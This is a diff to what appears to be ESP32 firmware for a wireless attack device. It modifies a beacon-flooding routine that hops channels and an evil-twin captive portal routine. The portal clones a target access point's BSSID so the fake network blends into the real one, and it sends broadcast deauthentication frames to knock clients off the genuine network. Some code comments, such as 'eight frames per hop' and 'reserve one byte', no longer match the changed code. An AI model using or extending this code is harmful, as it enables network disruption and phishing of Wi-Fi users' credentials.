@@ -1117,9 +1117,9 @@ void beaconTest(UI &ui) {
   uint32_t lastDraw = 0;
   uint8_t src[6] = {0x02, 0x00, 0x00, 0xA0, 0x00, 0x01};
   uint8_t frame[128];
-  int bch = 0;
-  int burst = 0;
+  int bch = 1;
   uint8_t hopIdx = 0;
+  uint32_t lastHop = 0;
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
@@ -1160,13 +1160,16 @@ void beaconTest(UI &ui) {
     // Hold one channel for a burst instead of retuning per frame. The radio
     // needs a few hundred microseconds to settle after a channel change, so
     // batching eight frames per hop roughly triples the usable airtime.
-    if (burst == 0) {
+    if (millis() - lastHop >= 120) {
+      lastHop = millis();
       hopIdx = (uint8_t)((hopIdx + 1) % 13);
       bch = 1 + hopIdx;
-      esp_wifi_set_channel(bch, WIFI_SECOND_CHAN_NONE);
-      burst = 32;
+      esp_err_t ce = esp_wifi_set_channel(bch, WIFI_SECOND_CHAN_NONE);
+      if (ce != ESP_OK) {
+        bch = 1;
+        esp_wifi_set_channel(1, WIFI_SECOND_CHAN_NONE);
+      }
     }
-    burst--;
     int ch = bch;
 
     uint8_t *p = frame;
@@ -1254,7 +1257,7 @@ void beaconTest(UI &ui) {
       t.drawString(buf, 12, 134, 1);
     }
 
-    // no delay: the channel burst is the throttle
+    delay(1);
     if ((count & 0x0F) == 0) yield();
   }
 
@@ -1793,6 +1796,8 @@ void portalTest(UI &ui) {
     }
     if (strlen(name) == 0) strcpy(name, "Free_WiFi");
     apSsid = name;
+    size_t nm = utf8Trim(apSsid.c_str(), 32);
+    apSsid = apSsid.substring(0, nm);
     channel = 6;
 
     static const char *providers[] = {
@@ -1865,7 +1870,7 @@ void portalTest(UI &ui) {
     // Reserve one byte when a suffix will be appended: softAP rejects a
     // 33-byte SSID, and a silent truncation mid-UTF-8 is worse than a short
     // name. The suffix is added below, so the limit depends on it.
-    size_t n = utf8Trim(apSsid.c_str(), 31);
+    size_t n = utf8Trim(apSsid.c_str(), 32);
     apSsid = apSsid.substring(0, n);
     // Both twin modes adopt the target BSSID so the original entry collapses
     // into one row in the phone's scan list. Broadcast kicks fire only while
@@ -1901,29 +1906,35 @@ void portalTest(UI &ui) {
   // Bruce runs the portal as a plain AP even while it injects. Raw frames go
   // out through WIFI_IF_AP, and the AP is already pinned to the target
   // channel, so there is no STA interface to fight the AP for the radio.
-  // Set the address while the interface is still down. esp_wifi_set_mac()
-  // refuses to touch an interface that is already started, which is why the
-  // clone used to come up on its own MAC and show as a second row.
+  // Clone the target's BSSID while the radio is OFF: IDF refuses
+  // esp_wifi_set_mac() on a running interface, and that refusal was why the
+  // clone kept landing on its own MAC (and taking the "_" fallback name).
   if (cloneBssid) {
     uint8_t m[6];
     memcpy(m, target.bssid, 6);
     esp_err_t e = esp_wifi_set_mac(WIFI_IF_AP, m);
-    Serial.printf("[PORTAL] clone bssid live err=%d\n", (int)e);
     if (e != ESP_OK) {
       esp_wifi_stop();
-      delay(60);
-      e = esp_wifi_set_mac(WIFI_IF_AP, m);
-      Serial.printf("[PORTAL] clone bssid stopped err=%d\n", (int)e);
-      esp_wifi_start();
       delay(80);
+      e = esp_wifi_set_mac(WIFI_IF_AP, m);
+      Serial.printf("[PORTAL] clone bssid set err=%d\n", (int)e);
     }
+    WiFi.mode(WIFI_AP);
+    delay(40);
     uint8_t cur[6] = {0};
     esp_wifi_get_mac(WIFI_IF_AP, cur);
+    if (memcmp(cur, m, 6) != 0) {
+      esp_wifi_stop();
+      delay(80);
+      esp_wifi_set_mac(WIFI_IF_AP, m);
+      esp_wifi_start();
+      delay(80);
+      esp_wifi_get_mac(WIFI_IF_AP, cur);
+    }
     bssidFail = (memcmp(cur, m, 6) != 0);
     if (bssidFail) {
-      // Could not take the address, so fall back to the trailing-space trick.
-      // Same look on screen, a separate profile to the phone, no key fight.
-      if (apSsid.length() > 31) apSsid = apSsid.substring(0, 31);
+      size_t z = utf8Trim(apSsid.c_str(), 31);
+      apSsid = apSsid.substring(0, z);
       apSsid += "_";
       shownSsid = apSsid;
       Serial.println("[PORTAL] bssid refused - falling back to suffixed SSID");
@@ -2228,7 +2239,6 @@ void portalTest(UI &ui) {
     setProbeLearning(false);
   }
   uint16_t seq = 0;
-  uint32_t lastDisassoc = 0;
   uint32_t pauseUntil = millis() + 6000;
   uint32_t lastJoinMs = 0;
   int joinFlaps = 0;
@@ -2268,7 +2278,7 @@ void portalTest(UI &ui) {
         }
         if (gAssocPending) {
           gAssocPending = false;
-          pauseUntil = millis() + 4000;
+          pauseUntil = millis() + 1800;
         }
         if (joined > 0) zeroPolls = 0;
         else if (millis() - lastZero >= 400) {
@@ -2289,7 +2299,7 @@ void portalTest(UI &ui) {
       kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
     }
 
-    if (doDeauth && !kickQuiet) {
+    if (doDeauth && !kickQuiet && !gAssocPending) {
       uint8_t f[26] = {0xC0, 0x00, 0x3a, 0x01,
                        0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
       memcpy(f + 10, target.bssid, 6);
@@ -2311,7 +2321,7 @@ void portalTest(UI &ui) {
       } else if (joined == 0 && zeroPolls >= 3 &&
                  millis() - lastBcast >= 220) {
         lastBcast = millis();
-        if (kickLearned(seq, target.bssid, 12) == 0) burst(2);
+        if (kickLearned(seq, target.bssid, 8) == 0) burst(2);
       }
     }
 
@@ -2333,11 +2343,11 @@ void portalTest(UI &ui) {
       t.setTextColor(C_MUTED, C_BG);
       t.drawString("MODE", 12, 70, 1);
       t.setTextColor(C_GREEN, C_BG);
-      ui.textFit(modeName, sbuf, sizeof(sbuf), 150, 2);
+      ui.textFit(modeName, sbuf, sizeof(sbuf), 156, 2);
       t.drawString(sbuf, 12, 80, 2);
 
       t.setTextColor(C_MUTED, C_BG);
-      t.drawString(doDeauth || mode != 2 ? "DISASSOC" : "PROVIDER", 12, 102, 1);
+      t.drawString(doDeauth ? "KICK" : "PROVIDER", 12, 102, 1);
       t.setTextColor(doDeauth && kickQuiet ? C_AMBER : C_GREEN, C_BG);
       const char *stateTxt = doDeauth ? (kickQuiet ? "QUIET" : "KICKING")
                                       : (mode == 2 ? provName : "clone only");
